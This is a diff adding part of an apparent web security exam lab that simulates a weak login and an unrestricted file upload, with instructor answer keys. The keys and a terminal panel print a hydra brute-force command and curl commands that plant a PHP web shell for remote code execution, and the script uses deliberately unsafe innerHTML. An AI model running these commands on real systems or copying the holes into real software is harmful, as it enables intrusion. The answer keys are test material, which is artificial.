+    <div id="tab-login" class="panel">
+      <div class="page-header">
+        <div>
+          <div class="page-title">Weak Login System</div>
+          <div class="page-sub">No rate limiting · Weak passwords allowed · Predictable sequential user IDs</div>
+        </div>
+        <div class="vuln-badge">CWE-521 / CWE-307</div>
+      </div>
+      <div class="alert alert-info">
+        <span class="alert-icon">📋</span>
+        <div class="alert-content">
+          <div class="alert-title">Exam Tasks</div>
+          (1) Identify vulnerabilities &nbsp;·&nbsp; (2) Explain attack path &nbsp;·&nbsp; (3) Suggest exploitation approach &nbsp;·&nbsp; (4) Recommend fixes &nbsp;·&nbsp; (5) Assign severity
+        </div>
+      </div>
+      <div class="grid-2">
+        <div>
+          <div class="card">
+            <div class="card-header"><div class="card-icon">🔑</div><div class="card-title">Login Portal — No Rate Limiting</div></div>
+            <div class="field">
+              <label>Username</label>
+              <input type="text" id="wl-user" placeholder="Try: admin, user001, user002" />
+            </div>
+            <div class="field">
+              <label>Password</label>
+              <input type="password" id="wl-pass" placeholder="Try: admin, 1234, password" />
+            </div>
+            <button class="btn btn-primary" onclick="weakLogin()">Login →</button>
+            <div style="margin-top:12px;display:flex;align-items:center;gap:8px;">
+              <span class="hint">Attempts:</span>
+              <span id="wl-attempts" style="font-family:'DM Mono',monospace;font-size:13px;font-weight:600;color:var(--red)">0</span>
+              <span class="hint"> — no lockout enforced</span>
+            </div>
+          </div>
+          <div class="card">
+            <div class="card-header"><div class="card-icon">📤</div><div class="card-title">Server Response</div></div>
+            <div class="output" id="wl-output">Waiting for login attempt...</div>
+          </div>
+          <div class="card">
+            <div class="card-header"><div class="card-icon">🗄</div><div class="card-title">Registered Users — Weak Passwords</div></div>
+            <div class="code-block" style="font-size:11.5px">
+              <span class="c-danger">user001</span> : password<br>
+              <span class="c-danger">user002</span> : 1234<br>
+              <span class="c-danger">user003</span> : qwerty<br>
+              <span class="c-danger">admin</span>   : admin<br>
+              <span class="c-danger">manager</span> : manager123<br><br>
+              <span class="c-comment">-- IDs are sequential: user001, user002...</span><br>
+              <span class="c-comment">-- Easily enumerated with Burp / Hydra</span>
+            </div>
+          </div>
+        </div>
+        <div>
+          <div class="card">
+            <div class="card-header"><div class="card-icon">📖</div><div class="card-title">Instructor Answer Key</div></div>
+            <details>
+              <summary>Reveal Answers</summary>
+              <div class="answer-body">
+                <div class="answer-section"><div class="answer-label">1. Vulnerabilities Identified</div>
+                  <li>No rate limiting / account lockout → unlimited brute-force</li>
+                  <li>Weak passwords accepted (admin/admin, 1234)</li>
+                  <li>Sequential predictable IDs → username enumeration</li>
+                  <li>No multi-factor authentication (MFA)</li></div>
+                <div class="answer-section"><div class="answer-label">2. Attack Path</div>
+                  <p>Enumerate usernames via predictable sequential IDs → use common wordlist to brute-force passwords → gain access → chain with IDOR to escalate privileges.</p></div>
+                <div class="answer-section"><div class="answer-label">3. Exploitation Approach</div>
+                  <p>Use <strong>Hydra</strong> or <strong>Burp Suite Intruder</strong> with rockyou.txt wordlist. No lockout means unlimited attempts with no delay penalty.</p>
+                  <p style="margin-top:5px"><code>hydra -L users.txt -P rockyou.txt http-post-form "/login:user=^USER^&pass=^PASS^:Invalid"</code></p></div>
+                <div class="answer-section"><div class="answer-label">4. Recommended Fixes</div>
+                  <li>Rate limiting: max 5 attempts → 15-min lockout</li>
+                  <li>Strong password policy: min 12 chars, complexity required</li>
+                  <li>Use UUIDs instead of sequential user IDs</li>
+                  <li>CAPTCHA after 3 failed attempts</li>
+                  <li>Implement MFA (TOTP or hardware key)</li></div>
+                <div class="answer-section"><div class="answer-label">5. Severity</div>
+                  <p>CVSS ~7.5 &nbsp;<span class="sev sev-high">HIGH</span></p></div>
+              </div>
+            </details>
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <!-- FILE UPLOAD -->
+    <div id="tab-upload" class="panel">
+      <div class="page-header">
+        <div>
+          <div class="page-title">Unrestricted File Upload</div>
+          <div class="page-sub">Mini Web App Assessment · Open port 80 · No file type validation</div>
+        </div>
+        <div class="vuln-badge">CWE-434 · OWASP A04</div>
+      </div>
+      <div class="alert alert-info">
+        <span class="alert-icon">📋</span>
+        <div class="alert-content">
+          <div class="alert-title">Exam Tasks</div>
+          (1) Define pentesting approach &nbsp;·&nbsp; (2) Identify vulnerabilities &nbsp;·&nbsp; (3) Explain one exploitation path &nbsp;·&nbsp; (4) Write mini report (Title, Description, Impact, Mitigation) &nbsp;·&nbsp; (5) Assign severity via CVSS logic
+        </div>
+      </div>
+      <div class="grid-2">
+        <div>
+          <div class="card">
+            <div class="card-header"><div class="card-icon">📁</div><div class="card-title">Upload Endpoint</div></div>
+            <div class="url-bar"><span class="url-label">URL</span> http://test-site.com:80/upload</div>
+            <div class="field">
+              <label>Select File — No Restrictions Enforced</label>
+              <input type="file" id="upload-file" />
+            </div>
+            <button class="btn btn-primary" onclick="doUpload()">Upload File →</button>
+            <div class="hint danger" style="margin-top:10px">⚠ In a real vulnerable server you could upload: <code>shell.php</code>, <code>malware.exe</code>, <code>.htaccess</code></div>
+          </div>
+          <div class="card">
+            <div class="card-header"><div class="card-icon">📄</div><div class="card-title">Uploaded Files</div></div>
+            <div id="upload-list">
+              <div class="file-item"><span>🖼</span><span class="file-name">profile_pic.jpg</span><span class="file-size">42 KB</span></div>
+            </div>
+            <div id="upload-output" class="output" style="margin-top:12px;display:none"></div>
+          </div>
+        </div>
+        <div>
+          <div class="card">
+            <div class="card-header"><div class="card-icon">🔬</div><div class="card-title">Pentest Approach — OWASP Methodology</div></div>
+            <div class="terminal">
+              <div><span class="t-comment"># Phase 1: Reconnaissance</span></div>
+              <div><span class="t-prompt">$</span> <span class="t-cmd">nmap -sV -p 80 target.com</span></div>
+              <div><span class="t-out">→ 80/tcp open (HTTP)</span></div><br>
+              <div><span class="t-comment"># Phase 2: Enumeration</span></div>
+              <div><span class="t-prompt">$</span> <span class="t-cmd">nikto -h http://target.com</span></div>
+              <div><span class="t-prompt">$</span> <span class="t-cmd">dirb http://target.com</span></div>
+              <div><span class="t-out">→ Found: /login  /upload  /profile</span></div><br>
+              <div><span class="t-comment"># Phase 3: Exploitation</span></div>
+              <div><span class="t-prompt">$</span> <span class="t-cmd">curl -F "file=@shell.php" http://target.com/upload</span></div>
+              <div><span class="t-prompt">$</span> <span class="t-cmd">curl "http://target.com/uploads/shell.php?cmd=id"</span></div>
+              <div><span class="t-warn">→ RCE achieved!  uid=www-data(33)</span></div>
+            </div>
+          </div>
+          <div class="card">
+            <div class="card-header"><div class="card-icon">📖</div><div class="card-title">Instructor Answer Key</div></div>
+            <details>
+              <summary>Reveal Answers</summary>
+              <div class="answer-body">
+                <div class="answer-section"><div class="answer-label">1. Pentesting Approach</div>
+                  <p>Recon → Enumeration → Vulnerability Analysis → Exploitation → Post-exploitation → Reporting (OWASP WSTG / PTES methodology)</p></div>
+                <div class="answer-section"><div class="answer-label">2. Possible Vulnerabilities</div>
+                  <li>Unrestricted file upload → RCE via web shell</li>
+                  <li>SQL Injection on login form</li>
+                  <li>Path traversal in file handling</li>
+                  <li>Default / weak credentials on login</li></div>
+                <div class="answer-section"><div class="answer-label">3. Exploitation Path</div>
+                  <p>Upload <code>shell.php</code> → server stores in <code>/uploads/</code> → request <code>/uploads/shell.php?cmd=id</code> → OS commands execute as web server user → Remote Code Execution (RCE).</p></div>
+                <div class="answer-section"><div class="answer-label">4. Mini Report</div>
+                  <li><strong>Title:</strong> Unrestricted File Upload Leading to RCE</li>
+                  <li><strong>Description:</strong> Upload endpoint accepts all file types with no server-side validation</li>
+                  <li><strong>Impact:</strong> Full server compromise, data exfiltration, ransomware deployment</li>
+                  <li><strong>Mitigation:</strong> Whitelist extensions; validate MIME server-side; store uploads outside web root; disable execution in upload dir</li></div>
+                <div class="answer-section"><div class="answer-label">5. CVSS Severity</div>
+                  <p>AV:Network · AC:Low · PR:Low · UI:None · S:Changed · C/I/A:High</p>
+                  <p style="margin-top:5px">Score: ~9.0 &nbsp;<span class="sev sev-critical">CRITICAL</span></p></div>
+              </div>
+            </details>
+          </div>
+        </div>
+      </div>
+    </div>
+
+  </main>
+</div>
+
+<script>
+const USERS = {
+  'admin':   {pass:'admin',      id:13,role:'Administrator'},
+  'alice':   {pass:'alice123',   id:10,role:'Employee'},
+  'bob':     {pass:'1234',       id:11,role:'Employee'},
+  'charlie': {pass:'password',  id:12,role:'Employee'},
+  'user001': {pass:'password',  id:1, role:'User'},
+  'user002': {pass:'1234',      id:2, role:'User'},
+  'manager': {pass:'manager123',id:14,role:'Manager'},
+};
+const PROFILES = {
+  10:{name:'Alice Johnson', email:'alice@corp.com',  role:'HR Manager', salary:'$75,000', ssn:'123-45-6789',phone:'+1-555-0101'},
+  11:{name:'Bob Smith',     email:'bob@corp.com',    role:'Developer',  salary:'$92,000', ssn:'987-65-4321',phone:'+1-555-0102'},
+  12:{name:'Charlie Brown', email:'charlie@corp.com',role:'Analyst',    salary:'$61,000', ssn:'555-44-3333',phone:'+1-555-0103'},
+  13:{name:'Admin User',    email:'admin@corp.com',  role:'Sysadmin',   salary:'$150,000',ssn:'000-00-0001',phone:'+1-555-0000'},
+};
+let wlAttempts = 0;
+
+function showTab(id, el) {
+  document.querySelectorAll('.panel').forEach(p => p.classList.remove('active'));
+  document.querySelectorAll('.nav-item').forEach(n => n.classList.remove('active'));
+  document.getElementById('tab-' + id).classList.add('active');
+  if (el) el.classList.add('active');
+}
+
+function showTabByName(id) {
+  document.querySelectorAll('.panel').forEach(p => p.classList.remove('active'));
+  document.querySelectorAll('.nav-item').forEach(n => {
+    n.classList.remove('active');
+    const txt = n.innerText.trim().toLowerCase();
+    const map = {sqli:'sql',xss:'xss',idor:'idor',login:'weak',upload:'file'};
+    if (txt.includes(map[id])) n.classList.add('active');
+  });
+  document.getElementById('tab-' + id).classList.add('active');
+}
+
+function setUser(name) {
+  document.getElementById('topbar-user').textContent = name;
+  document.getElementById('avatar-initials').textContent = name[0].toUpperCase();
+}
+
+function doSQLiLogin() {
+  const u = document.getElementById('sqli-user').value;
+  const p = document.getElementById('sqli-pass').value;
+  document.getElementById('sqli-live-query').textContent = `SELECT * FROM users WHERE username='${u}' AND password='${p}'`;
+  const out = document.getElementById('sqli-output');
+  const injected = u.match(/'.*--/) || u.toLowerCase().includes("' or '1'='1");
+  if (injected) {
+    out.className = 'output success';
+    out.textContent = `⚡ SQL INJECTION SUCCESSFUL!\nLogged in as: admin\nRole: Administrator\n\n💀 Authentication bypassed — the -- comment terminated the password check entirely.`;
+    setUser('admin (SQLi)');
+  } else if (USERS[u] && USERS[u].pass === p) {
+    out.className = 'output success';
+    out.textContent = `✅ Login successful!\nWelcome, ${u}!\nRole: ${USERS[u].role}`;
+    setUser(u);
+  } else {
+    out.className = 'output error';
+    out.textContent = USERS[u]
+      ? `❌ ERROR: Incorrect password for user '${u}'\n(Verbose error reveals the username is valid — another vulnerability!)`
+      : `❌ ERROR: User '${u}' not found in database`;
+  }
+}
+
+function postComment() {
+  const name = document.getElementById('xss-name').value || 'Anonymous';
+  const comment = document.getElementById('xss-comment').value;
+  if (!comment.trim()) return;
+  const div = document.createElement('div');
+  div.className = 'comment';
+  // INTENTIONALLY VULNERABLE — raw innerHTML
+  div.innerHTML = `<div class="comment-author">${name} · just now</div><div class="comment-body">${comment}</div>`;
+  document.getElementById('xss-comments').appendChild(div);
+  document.getElementById('xss-comment').value = '';
+}
+
+function loadProfile() {
+  const id = parseInt(document.getElementById('idor-id').value);
+  const container = document.getElementById('idor-profile');
+  const p = PROFILES[id];
+  if (p) {
+    const isOwn = (id === 10);
+    container.innerHTML = `
+      <div class="profile-card">
+        <div class="avatar">${p.name[0]}</div>
+        <div><div class="profile-name">${p.name}</div><div class="profile-role">${p.role}</div></div>
+        ${!isOwn ? '<span class="sev sev-high" style="margin-left:auto">⚠ IDOR</span>' : ''}
+      </div>
+      <div class="output ${!isOwn ? 'warn' : ''}">📧 Email:  ${p.email}\n💼 Role:   ${p.role}\n💰 Salary: ${p.salary}\n🪪 SSN:    ${p.ssn}\n📞 Phone:  ${p.phone}${!isOwn ? '\n\n⚠ IDOR: Viewing another user\'s private data without authorisation!' : ''}</div>`;
+  } else {
+    container.innerHTML = `<div class="output error">❌ User ID ${id} not found in database</div>`;
+  }
+}
+
+function weakLogin() {
+  const u = document.getElementById('wl-user').value;
+  const p = document.getElementById('wl-pass').value;
+  const out = document.getElementById('wl-output');
+  wlAttempts++;
+  document.getElementById('wl-attempts').textContent = wlAttempts;
+  if (USERS[u] && USERS[u].pass === p) {
+    out.className = 'output success';
+    out.textContent = `✅ Login successful!\nWelcome, ${u} (${USERS[u].role})\nAttempt #${wlAttempts} — no lockout triggered!`;
+    setUser(u);
+  } else {
+    out.className = 'output error';
+    out.textContent = `❌ Invalid credentials — Attempt #${wlAttempts}\nNo rate limiting enforced. Keep trying indefinitely!`;
+  }
+}
+
+function doUpload() {
+  const fi = document.getElementById('upload-file');
+  const out = document.getElementById('upload-output');
+  const list = document.getElementById('upload-list');
+  out.style.display = 'block';
+  if (!fi.files.length) { out.className='output error'; out.textContent='❌ No file selected'; return; }
+  const file = fi.files[0];
+  const ext = file.name.split('.').pop().toLowerCase();
+  const dangerous = ['php','php3','php5','phtml','exe','sh','py','asp','aspx','jsp','rb'];
+  if (dangerous.includes(ext)) {
+    out.className = 'output warn';
+    out.textContent = `⚡ FILE UPLOADED — NO VALIDATION!\n\nFilename: ${file.name}\nSize: ${(file.size/1024).toFixed(1)} KB\nStored at: /var/www/html/uploads/${file.name}\n\n💀 Accessible at: http://target.com/uploads/${file.name}\nAn attacker can now execute OS commands via:\nhttp://target.com/uploads/${file.name}?cmd=id`;
+  } else {
+    out.className = 'output success';
+    out.textContent = `✅ File uploaded successfully\n\nFilename: ${file.name}\nSize: ${(file.size/1024).toFixed(1)} KB\nStored at: /var/www/html/uploads/${file.name}`;
+  }
+  const item = document.createElement('div');
+  item.className = 'file-item';
+  item.innerHTML = `<span>${dangerous.includes(ext)?'⚠':'📄'}</span><span class="file-name">${file.name}</span><span class="file-size">${(file.size/1024).toFixed(1)} KB</span>`;
+  list.appendChild(item);
+  fi.value = '';
+}
+
+loadProfile();
+</script>
+</body>
+</html>
